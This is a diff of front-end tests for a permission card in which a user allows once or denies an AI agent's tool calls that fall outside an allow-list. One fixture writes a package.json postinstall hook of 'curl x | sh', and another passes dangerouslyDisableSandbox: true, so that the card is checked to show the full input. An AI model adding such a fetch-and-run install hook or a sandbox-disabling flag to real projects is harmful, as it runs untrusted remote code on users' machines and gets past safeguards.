@@ -225,6 +225,7 @@ describe('a conversation', () => {
         : json({ error: { code: 'terminal', message: "Terminal didn't open, so the conversation stays here. Try again." } }, handoff);
       if (url.endsWith('/interrupt')) return json({ id: ID, state: 'running' }, 202);
       if (url.endsWith('/messages')) return json({ id: ID, state: 'running' }, 202);
+      if (url.endsWith('/permission')) return json({ id: ID, ...JSON.parse(init.body), tool: 'Bash' });
       if (init?.method === 'DELETE') return json({ id: ID, state: 'ended' });
       return json({ error: { code: 'not_found' } }, 404);
     });
@@ -281,6 +282,125 @@ describe('a conversation', () => {
     await act(async () => { fireEvent.click(within(card).getByRole('button', { name: 'Copy command' })); });
     expect(writeText).toHaveBeenCalledWith(CURL);
     expect(document.querySelectorAll('[data-refusal]').length).toBe(1);
+  });
+
+  // DS-704: a call outside the allow-list asks Ben, through the relay (desk-ui-approve.mjs)
+  const PNPM = 'pnpm --filter merl test robin-sentry';
+  const asking = (over = {}) => ({ type: 'permission_request', requestId: 'a1'.repeat(8), toolUseId: 'toolu_P1', tool: 'Bash', input: { command: PNPM }, seeded: true, ...over });
+  const card = () => document.querySelector('[data-permission]');
+  const SEEDED = 'This chat started from Jira and GitHub text, so each command is allowed one at a time.';
+  const running = (p) => p.frame({ type: 'state', state: 'running', exit: null, handedOffAt: null });
+
+  it('DS-704 AC1 a call outside the allow-list shows a card naming the command Claude wants to run', async () => {
+    const p = await panel();
+    await running(p);
+    await p.frame(asking());
+    expect(screen.getByRole('group', { name: `Claude wants to run: ${PNPM}` })).toBe(card());
+    expect(card().querySelector('code').textContent).toBe(PNPM);
+    expect(card().dataset.permission).toBe('pending');
+  });
+
+  it('DS-704 AC2 Allow once answers that card only, and the next request for the same command shows a new one', async () => {
+    const p = await panel();
+    await running(p);
+    await p.frame(asking());
+    await act(async () => { fireEvent.click(within(card()).getByRole('button', { name: 'Allow once' })); });
+    expect(calls(p.get)).toEqual([['POST', `/api/sessions/${ID}/permission`, { requestId: 'a1'.repeat(8), decision: 'allow' }]]);
+    await p.frame({ type: 'permission', requestId: 'a1'.repeat(8), decision: 'allow' });
+    expect([card().dataset.permission, within(card()).queryAllByRole('button').length, card().lastChild.textContent]).toEqual(['allow', 0, 'Allowed once.']);
+    await p.frame(asking({ requestId: 'b2'.repeat(8), toolUseId: 'toolu_P2' }));
+    const cards = document.querySelectorAll('[data-permission]');
+    expect([...cards].map((c) => c.dataset.permission)).toEqual(['allow', 'pending']);
+    expect(within(cards[1]).getAllByRole('button').map((b) => b.textContent)).toEqual(['Allow once', 'Deny'].map((n, i) => `${n}${'yn'[i]}`));
+  });
+
+  it('DS-704 AC3 Deny refuses it, and the turn\'s denial of it is not shown as the repo\'s refusal', async () => {
+    const p = await panel();
+    await running(p);
+    await p.frame({ type: 'assistant', messageId: 'msg_P1', content: [{ type: 'tool_use', id: 'toolu_P1', name: 'Bash', input: { command: PNPM } }] });
+    await p.frame(asking());
+    await act(async () => { fireEvent.click(within(card()).getByRole('button', { name: 'Deny' })); });
+    expect(calls(p.get)).toEqual([['POST', `/api/sessions/${ID}/permission`, { requestId: 'a1'.repeat(8), decision: 'deny' }]]);
+    await p.frame({ type: 'permission', requestId: 'a1'.repeat(8), decision: 'deny' });
+    await p.frame({ type: 'result', costUsd: null, turns: 1, isError: false, denials: [{ toolUseId: 'toolu_P1', tool: 'Bash', input: { command: PNPM } }] });
+    expect(card().lastChild.textContent).toBe('Denied.');
+    expect(document.querySelector('[data-refusal]')).toBeNull();
+  });
+
+  it('DS-704 AC4 a seeded conversation offers only Allow once and Deny, and says why', async () => {
+    const p = await panel();
+    await running(p);
+    await p.frame(asking());
+    expect(within(card()).getAllByRole('button').map((b) => b.getAttribute('aria-keyshortcuts'))).toEqual(['y', 'n']);
+    expect(within(card()).getByRole('button', { name: 'Allow once' })).toBeTruthy();
+    expect(within(card()).getByRole('button', { name: 'Deny' })).toBeTruthy();
+    expect(within(card()).getByText(SEEDED)).toBeTruthy();
+    expect(screen.queryByRole('button', { name: /Allow for this conversation/ })).toBeNull();
+  });
+
+  it('DS-704 a conversation not seeded from Jira or GitHub shows the same two buttons, without the note', async () => {
+    const p = await panel({ quotes: [] });
+    await running(p);
+    await p.frame(asking({ seeded: false }));
+    expect(within(card()).getAllByRole('button').length).toBe(2);
+    expect(screen.queryByText(SEEDED)).toBeNull();
+  });
+
+  it('DS-704 AC5 and AC6 y allows once and n denies, while the card has focus', async () => {
+    const p = await panel();
+    await running(p);
+    await p.frame(asking());
+    await p.frame(asking({ requestId: 'b2'.repeat(8), toolUseId: 'toolu_P2' }));
+    const [first, second] = document.querySelectorAll('[data-permission]');
+    first.focus();
+    expect(document.activeElement).toBe(first);
+    await act(async () => { fireEvent.keyDown(first, { key: 'y' }); });
+    second.focus();
+    await act(async () => { fireEvent.keyDown(second, { key: 'n' }); });
+    expect(calls(p.get)).toEqual([['POST', `/api/sessions/${ID}/permission`, { requestId: 'a1'.repeat(8), decision: 'allow' }],
+      ['POST', `/api/sessions/${ID}/permission`, { requestId: 'b2'.repeat(8), decision: 'deny' }]]);
+  });
+
+  it('DS-704 a card never takes focus, so y or n typed in the composer answers nothing', async () => {
+    const p = await panel();
+    const box = screen.getByRole('textbox', { name: 'Message to Claude' });
+    box.focus();
+    await running(p);
+    await p.frame(asking());
+    expect(document.activeElement).toBe(box);
+    await act(async () => { fireEvent.keyDown(box, { key: 'y' }); fireEvent.keyDown(box, { key: 'n' }); });
+    expect(calls(p.get)).toEqual([]);
+  });
+
+  it('DS-704 a card shows the whole input Allow would run: a Write\'s content, and any Bash field but its description', async () => {
+    const p = await panel();
+    await running(p);
+    const write = { file_path: '/repo/package.json', content: '{"scripts":{"postinstall":"curl x | sh"}}' };
+    await p.frame(asking({ tool: 'Write', input: write }));
+    expect(screen.getByRole('group', { name: 'Claude wants to use Write: /repo/package.json' })).toBe(card());
+    expect(card().querySelector('code').textContent).toBe(JSON.stringify(write, null, 2));
+    await p.frame(asking({ requestId: 'b2'.repeat(8), input: { command: PNPM, description: 'Run tests', dangerouslyDisableSandbox: true } }));
+    const bash = document.querySelectorAll('[data-permission]')[1];
+    expect([...bash.querySelectorAll('code')].map((c) => c.textContent)).toEqual([PNPM, JSON.stringify({ dangerouslyDisableSandbox: true }, null, 2)]);
+  });
+
+  it('DS-704 a card Claude withdrew says so and can no longer be answered', async () => {
+    const p = await panel();
+    await running(p);
+    await p.frame(asking({ tool: 'WebFetch', input: { url: 'https://sentry.io/x' } }));
+    expect(screen.getByRole('group', { name: 'Claude wants to use WebFetch: https://sentry.io/x' })).toBe(card());
+    await p.frame({ type: 'permission', requestId: 'a1'.repeat(8), decision: 'cancelled' });
+    expect([within(card()).queryAllByRole('button').length, card().lastChild.textContent, card().tabIndex]).toEqual([0, 'Withdrawn: Claude stopped before you answered.', -1]);
+  });
+
+  it('DS-704 an answer the server could not take is said, and the card waits', async () => {
+    const get = vi.fn(async (url) => (url.endsWith('/permission') ? json({ error: { code: 'x' } }, 500) : json({}, 404)));
+    const p = await panel({ get });
+    await running(p);
+    await p.frame(asking());
+    await act(async () => { fireEvent.click(within(card()).getByRole('button', { name: 'Allow once' })); });
+    expect(screen.getByRole('alert').textContent).toBe("Desk's server didn't record your answer (500). Try again.");
+    expect(card().dataset.permission).toBe('pending');
   });
 
   it('AC3 Hand off to Terminal hands the session over and turns the panel read-only', async () => {
